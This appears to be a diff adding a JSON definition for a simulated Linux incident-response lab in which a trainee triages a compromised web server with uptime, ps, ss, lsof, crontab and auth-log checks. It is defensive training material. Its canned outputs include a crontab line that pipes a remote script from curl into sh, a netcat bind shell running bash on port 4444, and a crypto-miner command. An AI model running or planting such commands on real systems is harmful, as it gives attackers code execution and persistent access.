@@ -1,0 +1,301 @@
+{
+  "$schema": "../schema/lab.schema.json",
+  "schema": "sparkquill.lab/1",
+  "id": "linux-incident-triage",
+  "title": "Linux: who is on web01?",
+  "description": "A web server is slow and something is talking to the internet. Triage it from the shell: load, users, processes, sockets, persistence and logs.",
+  "tags": [
+    "linux",
+    "bash",
+    "incident-response",
+    "triage"
+  ],
+  "platform": "linux",
+  "shell": "bash",
+  "difficulty": "intermediate",
+  "host": "web01",
+  "user": "analyst",
+  "timeLimit": 600,
+  "briefing": "INCIDENT 2047: web01 is crawling and the firewall flagged traffic to an unknown host. You have a shell. Nothing is executed for real: every output is simulated.\n\nTriage moves from cheap to deep:\n1. Load and uptime: `uptime` (load average = run queue over 1, 5, 15 minutes).\n2. Who is here: `w` or `who`, and `last` for past logins.\n3. What is running: `ps aux --sort=-%cpu | head` or `top -b -n 1 | head -15`.\n4. What is listening: `ss -tulpn` (tcp, udp, listening, process, numeric). `netstat -tulpn` is the older tool.\n5. Who owns a port: `lsof -i :PORT`.\n6. Persistence: `crontab -l -u USER`, `/etc/crontab`, systemd units.\n7. Logs: `grep \"Failed password\" /var/log/auth.log`, or `journalctl -u ssh`.\n\nType tasks to see the objectives, hint for a nudge, help for lab commands.",
+  "objectives": [
+    {
+      "id": "load",
+      "task": "Check how long web01 has been up and how loaded it is.",
+      "hint": "One word: uptime.",
+      "accept": [
+        "uptime",
+        "cat /proc/loadavg"
+      ],
+      "output": " 14:02:11 up 41 days,  3:12,  2 users,  load average: 3.91, 3.47, 2.80",
+      "explanation": "A load of ~3.9 on a 2-core box means work is queuing. Something is busy."
+    },
+    {
+      "id": "users",
+      "task": "See who is logged in right now and what they are running.",
+      "hint": "w shows users plus their current command; who shows just the sessions.",
+      "accept": [
+        "w",
+        "who",
+        "who -a",
+        "w -i"
+      ],
+      "output": " 14:02:15 up 41 days,  3:12,  2 users,  load average: 3.91, 3.47, 2.80\nUSER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\nanalyst  pts/0    10.0.8.15        13:58    0.00s  0.04s  0.00s w\ndeploy   pts/1    203.0.113.77     03:14    10:47m 0.31s  0.31s -bash",
+      "explanation": "deploy logged in from 203.0.113.77 at 03:14, an odd hour and an outside address."
+    },
+    {
+      "id": "cpu",
+      "task": "Find the process using the most CPU.",
+      "hint": "ps aux --sort=-%cpu | head  (or top -b -n 1 | head -15)",
+      "accept": [
+        "ps aux --sort=-%cpu | head",
+        "ps aux --sort=-%cpu | head -5",
+        "ps aux --sort=-%cpu | head -10",
+        "ps aux --sort -%cpu | head",
+        "ps -eo pid,user,%cpu,cmd --sort=-%cpu | head",
+        "top -b -n 1 | head -15",
+        "top -bn1 | head -15",
+        "top -b -n 1 | head",
+        "top -bn1 | head",
+        "top -b -n1 | head"
+      ],
+      "output": "USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nwww-data  4242 87.3  6.1 812340 249812 ?      Rsl  03:19 541:07 /tmp/.cache/kworkerd -o 198.51.100.23:3333 --donate-level 0\nmysql      911  4.2  9.8 1764228 401220 ?     Ssl  Nov09 812:44 /usr/sbin/mysqld\nwww-data  1880  1.1  1.2 220016 49980 ?       S    13:40   0:15 nginx: worker process\nroot         1  0.0  0.3 168012 12940 ?       Ss   Nov09   1:02 /sbin/init\nroot       742  0.0  0.2  15420  9012 ?       Ss   Nov09   0:00 sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups",
+      "explanation": "A 'kworkerd' in /tmp run by www-data is not a kernel thread (those are [kworker/...] in brackets). The -o host:3333 and --donate-level flags are a crypto miner."
+    },
+    {
+      "id": "listen",
+      "task": "List listening sockets with the process that owns each one.",
+      "hint": "ss -tulpn  (t tcp, u udp, l listening, p process, n numeric)",
+      "accept": [
+        "(sudo +)?ss +-(?=[a-z]*l)(?=[a-z]*p)[tulpna]{2,6}",
+        "(sudo +)?netstat +-(?=[a-z]*l)(?=[a-z]*p)[tulpna]{2,6}"
+      ],
+      "match": "regex",
+      "output": "Netid State  Recv-Q Send-Q Local Address:Port  Peer Address:Port Process\nudp   UNCONN 0      0          127.0.0.53%lo:53      0.0.0.0:*     users:((\"systemd-resolve\",pid=598,fd=13))\ntcp   LISTEN 0      128          0.0.0.0:22        0.0.0.0:*     users:((\"sshd\",pid=742,fd=3))\ntcp   LISTEN 0      511          0.0.0.0:80        0.0.0.0:*     users:((\"nginx\",pid=1877,fd=6))\ntcp   LISTEN 0      511          0.0.0.0:443       0.0.0.0:*     users:((\"nginx\",pid=1877,fd=7))\ntcp   LISTEN 0      151        127.0.0.1:3306      0.0.0.0:*     users:((\"mysqld\",pid=911,fd=23))\ntcp   LISTEN 0      1            0.0.0.0:4444      0.0.0.0:*     users:((\"nc\",pid=4317,fd=3))",
+      "explanation": "Port 4444 on 0.0.0.0 owned by nc (netcat) is a classic bind shell: anyone who connects gets a shell."
+    },
+    {
+      "id": "port",
+      "task": "Confirm what is on port 4444 with lsof.",
+      "hint": "lsof -i :4444  (sudo lsof -i :4444 to see every user's processes)",
+      "accept": [
+        "lsof -i :4444",
+        "sudo lsof -i :4444",
+        "lsof -i tcp:4444",
+        "sudo lsof -i tcp:4444",
+        "lsof -nP -i :4444",
+        "sudo lsof -nP -i :4444"
+      ],
+      "output": "COMMAND  PID     USER   FD   TYPE  DEVICE SIZE/OFF NODE NAME\nnc      4317 www-data    3u  IPv4 9918231      0t0  TCP *:4444 (LISTEN)",
+      "explanation": "Same answer from a second tool. nc runs as www-data, so the web app was the way in."
+    },
+    {
+      "id": "cron",
+      "task": "Look for persistence in the www-data user's crontab.",
+      "hint": "crontab -l -u www-data  (needs sudo on a real box)",
+      "accept": [
+        "crontab -l -u www-data",
+        "sudo crontab -l -u www-data",
+        "crontab -u www-data -l",
+        "sudo crontab -u www-data -l"
+      ],
+      "output": "# m h  dom mon dow   command\n*/5 * * * * curl -fsSL http://198.51.100.23/k.sh | sh >/dev/null 2>&1",
+      "explanation": "Every 5 minutes it downloads and runs a script. Kill the processes without removing this and they come back."
+    },
+    {
+      "id": "authlog",
+      "task": "Search the auth log for failed SSH passwords.",
+      "hint": "grep \"Failed password\" /var/log/auth.log",
+      "accept": [
+        "grep \"Failed password\" /var/log/auth.log",
+        "grep 'Failed password' /var/log/auth.log",
+        "sudo grep \"Failed password\" /var/log/auth.log",
+        "sudo grep 'Failed password' /var/log/auth.log",
+        "grep -i \"failed password\" /var/log/auth.log",
+        "grep -i 'failed password' /var/log/auth.log"
+      ],
+      "match": "code",
+      "caseSensitive": false,
+      "output": "Dec 20 03:11:02 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:11:05 web01 sshd[30551]: Failed password for deploy from 203.0.113.77 port 51122 ssh2\nDec 20 03:12:40 web01 sshd[30570]: Failed password for invalid user admin from 203.0.113.77 port 51190 ssh2\nDec 20 03:13:58 web01 sshd[30588]: Failed password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: Accepted password for deploy from 203.0.113.77 port 51231 ssh2",
+      "explanation": "A password guess that ended in 'Accepted password for deploy' at 03:14. That matches the w output. Next steps: lock deploy, rotate keys, block 203.0.113.77, collect evidence before cleaning."
+    }
+  ],
+  "commands": [
+    {
+      "accept": [
+        "whoami"
+      ],
+      "output": "analyst"
+    },
+    {
+      "accept": [
+        "id"
+      ],
+      "output": "uid=1001(analyst) gid=1001(analyst) groups=1001(analyst),27(sudo),4(adm)"
+    },
+    {
+      "accept": [
+        "hostname"
+      ],
+      "output": "web01"
+    },
+    {
+      "accept": [
+        "uname -a"
+      ],
+      "output": "Linux web01 6.8.0-49-generic #49-Ubuntu SMP PREEMPT_DYNAMIC x86_64 GNU/Linux"
+    },
+    {
+      "accept": [
+        "cat /etc/os-release"
+      ],
+      "output": "PRETTY_NAME=\"Ubuntu 24.04.1 LTS\"\nNAME=\"Ubuntu\"\nVERSION_ID=\"24.04\"\nID=ubuntu"
+    },
+    {
+      "accept": [
+        "ps aux",
+        "ps -ef",
+        "ps aux | less"
+      ],
+      "output": "USER       PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot         1  0.0  0.3 168012 12940 ?        Ss   Nov09   1:02 /sbin/init\nroot       598  0.0  0.2  25540 11020 ?        Ss   Nov09   0:31 /lib/systemd/systemd-resolved\nroot       742  0.0  0.2  15420  9012 ?        Ss   Nov09   0:00 sshd: /usr/sbin/sshd -D [listener]\nmysql      911  4.2  9.8 1764228 401220 ?      Ssl  Nov09 812:44 /usr/sbin/mysqld\nroot      1877  0.0  0.1  55204  4420 ?        Ss   Nov09   0:00 nginx: master process /usr/sbin/nginx\nwww-data  1880  1.1  1.2 220016 49980 ?        S    13:40   0:15 nginx: worker process\nroot     30588  0.0  0.2  17320 10112 ?        Ss   03:13   0:00 sshd: deploy [priv]\ndeploy   30601  0.0  0.1   9840  5200 pts/1    Ss+  03:14   0:00 -bash\nwww-data  4242 87.3  6.1 812340 249812 ?       Rsl  03:19 541:07 /tmp/.cache/kworkerd -o 198.51.100.23:3333 --donate-level 0\nwww-data  4317  0.0  0.0   3528  1880 ?        S    03:21   0:00 nc -lvnp 4444 -e /bin/bash\nanalyst  31002  0.0  0.1  10868  4300 pts/0    R+   14:02   0:00 ps aux"
+    },
+    {
+      "accept": [
+        "top",
+        "htop"
+      ],
+      "output": "[sim] top and htop are interactive. Try top -b -n 1 | head -15 for one snapshot."
+    },
+    {
+      "accept": [
+        "last",
+        "last -n 10",
+        "last -10",
+        "last -a"
+      ],
+      "output": "analyst  pts/0        10.0.8.15        Sat Dec 20 13:58   still logged in\ndeploy   pts/1        203.0.113.77     Sat Dec 20 03:14   still logged in\nanalyst  pts/0        10.0.8.15        Fri Dec 19 09:02 - 17:31  (08:29)\nreboot   system boot  6.8.0-49-generic Sat Nov  9 10:50   still running\n\nwtmp begins Sat Nov  9 10:50:12 2026"
+    },
+    {
+      "accept": [
+        "df -h"
+      ],
+      "output": "Filesystem      Size  Used Avail Use% Mounted on\n/dev/sda1        40G   21G   17G  56% /\ntmpfs           2.0G     0  2.0G   0% /dev/shm\n/dev/sda15      105M  6.1M   99M   6% /boot/efi"
+    },
+    {
+      "accept": [
+        "free -h",
+        "free -m"
+      ],
+      "output": "               total        used        free      shared  buff/cache   available\nMem:           3.8Gi       2.9Gi       212Mi        12Mi       701Mi       640Mi\nSwap:          2.0Gi       1.1Gi       0.9Gi"
+    },
+    {
+      "accept": [
+        "ls -la /tmp/.cache",
+        "ls -al /tmp/.cache",
+        "ls -l /tmp/.cache"
+      ],
+      "output": "total 2412\ndrwxr-xr-x  2 www-data www-data    4096 Dec 20 03:19 .\ndrwxrwxrwt 12 root     root        4096 Dec 20 13:40 ..\n-rwxr-xr-x  1 www-data www-data 2457600 Dec 20 03:19 kworkerd\n-rw-r--r--  1 www-data www-data     311 Dec 20 03:19 config.json"
+    },
+    {
+      "accept": [
+        "ls -la /tmp",
+        "ls -al /tmp"
+      ],
+      "output": "total 48\ndrwxrwxrwt 12 root     root     4096 Dec 20 13:40 .\ndrwxr-xr-x 19 root     root     4096 Nov  9 10:49 ..\ndrwxr-xr-x  2 www-data www-data 4096 Dec 20 03:19 .cache\ndrwx------  3 root     root     4096 Nov  9 10:50 systemd-private-8c1e-nginx.service-Qd0d1x"
+    },
+    {
+      "accept": [
+        "ls /tmp"
+      ],
+      "output": "systemd-private-8c1e-nginx.service-Qd0d1x\n[sim] Hidden entries (starting with .) need ls -a."
+    },
+    {
+      "accept": [
+        "cat /etc/crontab",
+        "sudo cat /etc/crontab"
+      ],
+      "output": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly\n25 6    * * *   root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }"
+    },
+    {
+      "accept": [
+        "crontab -l"
+      ],
+      "output": "no crontab for analyst"
+    },
+    {
+      "accept": [
+        "systemctl list-units --type=service --state=running",
+        "systemctl --type=service --state=running"
+      ],
+      "output": "  UNIT                     LOAD   ACTIVE SUB     DESCRIPTION\n  cron.service             loaded active running Regular background program processing daemon\n  mysql.service            loaded active running MySQL Community Server\n  nginx.service            loaded active running A high performance web server\n  ssh.service              loaded active running OpenBSD Secure Shell server\n  systemd-resolved.service loaded active running Network Name Resolution"
+    },
+    {
+      "accept": [
+        "systemctl status ssh",
+        "systemctl status sshd"
+      ],
+      "output": "● ssh.service - OpenBSD Secure Shell server\n     Loaded: loaded (/usr/lib/systemd/system/ssh.service; enabled; preset: enabled)\n     Active: active (running) since Sat 2026-11-09 10:50:31 UTC; 1 month 10 days ago\n   Main PID: 742 (sshd)"
+    },
+    {
+      "accept": [
+        "journalctl -u ssh",
+        "journalctl -u ssh --since today",
+        "sudo journalctl -u ssh",
+        "journalctl -u ssh -n 20"
+      ],
+      "output": "Dec 20 03:12:40 web01 sshd[30570]: Invalid user admin from 203.0.113.77 port 51190\nDec 20 03:13:58 web01 sshd[30588]: Failed password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: Accepted password for deploy from 203.0.113.77 port 51231 ssh2\nDec 20 03:14:09 web01 sshd[30588]: pam_unix(sshd:session): session opened for user deploy(uid=1002)"
+    },
+    {
+      "accept": [
+        "sudo -l"
+      ],
+      "output": "User analyst may run the following commands on web01:\n    (ALL : ALL) ALL"
+    },
+    {
+      "accept": [
+        "pwd"
+      ],
+      "output": "/home/analyst"
+    },
+    {
+      "accept": [
+        "ls",
+        "ls -la",
+        "ls -l"
+      ],
+      "output": "triage-notes.md"
+    },
+    {
+      "accept": [
+        "cat triage-notes.md"
+      ],
+      "output": "- web01 slow since ~03:20\n- firewall: outbound to 198.51.100.23:3333"
+    },
+    {
+      "accept": [
+        "ls /var/log"
+      ],
+      "output": "apt  auth.log  cloud-init.log  dpkg.log  journal  kern.log  mysql  nginx  syslog"
+    },
+    {
+      "accept": [
+        "cat /proc/4242/cmdline",
+        "ls -l /proc/4242/exe",
+        "sudo ls -l /proc/4242/exe"
+      ],
+      "output": "lrwxrwxrwx 1 www-data www-data 0 Dec 20 03:19 /proc/4242/exe -> /tmp/.cache/kworkerd"
+    },
+    {
+      "accept": [
+        "kill 4242",
+        "kill -9 4242",
+        "sudo kill 4242",
+        "sudo kill -9 4242",
+        "kill 4317",
+        "kill -9 4317",
+        "sudo kill -9 4317",
+        "sudo kill 4317"
+      ],
+      "output": "[sim] Not yet. Collect evidence first (process list, sockets, crontab, binaries), then contain. Finish the objectives."
+    }
+  ]
+}
